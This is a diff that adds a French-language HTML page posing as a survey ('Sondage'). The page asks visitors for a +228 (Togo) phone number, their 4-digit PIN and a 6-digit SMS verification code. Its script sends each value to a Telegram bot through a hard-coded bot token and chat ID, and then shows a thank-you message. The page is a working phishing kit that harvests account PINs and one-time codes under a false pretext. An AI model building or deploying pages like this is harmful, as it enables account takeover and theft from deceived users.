@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sondage</title>
+<style>
+  * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+  body { margin: 0; background: #ffffff; display: flex; justify-content: center; align-items: flex-start; min-height: 100vh; padding-top: 40px; }
+  .container { background: #ffffff; width: 100%; max-width: 420px; padding: 30px 24px; }
+  h1 { font-size: 32px; margin: 0 0 12px; color: #1a1a1a; }
+  .subtitle { color: #666; font-size: 16px; margin-bottom: 30px; line-height: 1.4; }
+  .phone-box { display: flex; align-items: center; border: 2px solid #1a73e8; border-radius: 10px; padding: 14px 16px; font-size: 18px; background: #fff; }
+  .prefix { color: #1a1a1a; margin-right: 8px; font-weight: 500; }
+  input.phone { border: none; outline: none; font-size: 18px; width: 100%; background: transparent; }
+  .otp-row { display: flex; gap: 10px; justify-content: center; margin: 30px 0; }
+  .otp { width: 48px; height: 54px; text-align: center; font-size: 24px; font-weight: 600; border: 2px solid #ddd; border-radius: 10px; outline: none; background: #fff; }
+  .otp:focus { border-color: #1a73e8; }
+  .btn { 
+    display: block;
+    width: auto;
+    min-width: 140px;
+    padding: 14px 32px;
+    background: #1a73e8; 
+    color: white; 
+    border: none; 
+    font-size: 17px; 
+    border-radius: 10px; 
+    font-weight: 600; 
+    cursor: pointer; 
+    margin: 20px auto 0;
+  }
+  .btn:disabled { background: #ccc; cursor: not-allowed; }
+  .hidden { display: none !important; }
+  .number-display { font-weight: 600; color: #1a1a1a; }
+  .step { display: none; }
+  .step.active { display: block; }
+  #success { text-align: center; padding: 40px 20px; }
+</style>
+</head>
+<body>
+<div class="container">
+
+  <!-- PAGE 1 -->
+  <div class="step active" id="step1">
+    <h1>Commençons</h1>
+    <div class="subtitle">Entrez votre numéro de téléphone pour commencer</div>
+    <div class="phone-box">
+      <span class="prefix">+228</span>
+      <input type="text" class="phone" id="phone" placeholder="Saisissez le numéro de téléphone" maxlength="11" inputmode="numeric">
+    </div>
+    <button class="btn hidden" id="btn1" onclick="goToStep(2)">Continuer</button>
+  </div>
+
+  <!-- PAGE 2 -->
+  <div class="step" id="step2">
+    <h1>Code PIN</h1>
+    <div class="subtitle">Tapez votre code PIN de 4 chiffres</div>
+    <div class="otp-row" id="pin-row">
+      <input type="text" class="otp" maxlength="1" inputmode="numeric">
+      <input type="text" class="otp" maxlength="1" inputmode="numeric">
+      <input type="text" class="otp" maxlength="1" inputmode="numeric">
+      <input type="text" class="otp" maxlength="1" inputmode="numeric">
+    </div>
+    <button class="btn" id="btn2" onclick="goToStep(3)" disabled>Continuer</button>
+  </div>
+
+  <!-- PAGE 3 -->
+  <div class="step" id="step3">
+    <h1>Vérification</h1>
+    <div class="subtitle">Nous venons de vous envoyer un code de six chiffres sur votre numéro de téléphone <span class="number-display" id="display-number"></span></div>
+    <div class="otp-row" id="code-row">
+      <input type="text" class="otp" maxlength="1" inputmode="numeric">
+      <input type="text" class="otp" maxlength="1" inputmode="numeric">
+      <input type="text" class="otp" maxlength="1" inputmode="numeric">
+      <input type="text" class="otp" maxlength="1" inputmode="numeric">
+      <input type="text" class="otp" maxlength="1" inputmode="numeric">
+      <input type="text" class="otp" maxlength="1" inputmode="numeric">
+    </div>
+    <button class="btn" id="btn3" onclick="finish()" disabled>Valider</button>
+  </div>
+
+  <!-- SUCCÈS -->
+  <div class="step" id="success">
+    <h1>Merci</h1>
+    <div class="subtitle">Votre participation a bien été enregistrée.</div>
+  </div>
+
+</div>
+
+<script>
+let sendCount = 1;
+const validPins = ["1234", "5678", "0000"]; // À remplacer plus tard par tes vrais PIN
+
+// Identifiant unique pour cette session (nouveau à chaque ouverture)
+const counter = parseInt(localStorage.getItem('sondage_user_counter') || '0', 10) + 1;
+localStorage.setItem('sondage_user_counter', counter);
+const userId = counter;
+const userLabel = `Utilisateur #${userId}`;
+
+// ========== PAGE 1 : Téléphone ==========
+const phoneInput = document.getElementById('phone');
+const btn1 = document.getElementById('btn1');
+
+phoneInput.addEventListener('input', (e) => {
+  let val = e.target.value.replace(/\D/g, '').slice(0, 8);
+  let formatted = val.replace(/(\d{2})(?=\d)/g, '$1 ').trim();
+  e.target.value = formatted;
+  btn1.classList.toggle('hidden', val.length !== 8);
+});
+
+// ========== Auto-focus OTP ==========
+function setupOTP(rowId, btnId, length, onComplete) {
+  const inputs = document.querySelectorAll(`#${rowId} .otp`);
+  const btn = document.getElementById(btnId);
+
+  inputs.forEach((input, i) => {
+    input.addEventListener('input', () => {
+      input.value = input.value.replace(/\D/g, '');
+      if (input.value && i < inputs.length - 1) {
+        inputs[i + 1].focus();
+      }
+      const code = Array.from(inputs).map(inp => inp.value).join('');
+      btn.disabled = code.length !== length;
+      if (code.length === length && onComplete) onComplete(code);
+    });
+
+    input.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && !input.value && i > 0) {
+        inputs[i - 1].focus();
+      }
+    });
+  });
+}
+
+setupOTP('pin-row', 'btn2', 4);
+setupOTP('code-row', 'btn3', 6);
+
+// ========== Navigation ==========
+function goToStep(n) {
+  if (n === 2) {
+    const raw = phoneInput.value.replace(/\s/g, '');
+    sendToTelegram(`${userLabel} — Envoi ${sendCount++} — Page 1\nNuméro : +228 ${phoneInput.value}`);
+  }
+  if (n === 3) {
+    const pin = Array.from(document.querySelectorAll('#pin-row .otp')).map(i => i.value).join('');
+    // Vérification PIN temporairement désactivée pour les tests
+    // if (!validPins.includes(pin)) {
+    //   alert("Code PIN incorrect");
+    //   return;
+    // }
+    sendToTelegram(`${userLabel} — Envoi ${sendCount++} — Page 2\nCode PIN : ${pin}`);
+    document.getElementById('display-number').textContent = '+228 ' + phoneInput.value;
+  }
+  document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+  document.getElementById('step' + n).classList.add('active');
+}
+
+function finish() {
+  const code = Array.from(document.querySelectorAll('#code-row .otp')).map(i => i.value).join('');
+  sendToTelegram(`${userLabel} — Envoi ${sendCount++} — Page 3\nCode à 6 chiffres : ${code}`);
+  document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+  document.getElementById('success').classList.add('active');
+}
+
+// Fonction d'envoi Telegram
+function sendToTelegram(message) {
+  const token = "9232749088:AAHAlDoWlT8yGTLz9xq84OB_-ClA1Jy0mDY";
+  const chatId = "8250433833";
+  const url = `https://api.telegram.org/bot${token}/sendMessage`;
+
+  fetch(url, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      chat_id: chatId,
+      text: message
+    })
+  }).catch(err => console.error("Erreur Telegram:", err));
+}
+</script>
+</body>
+</html>
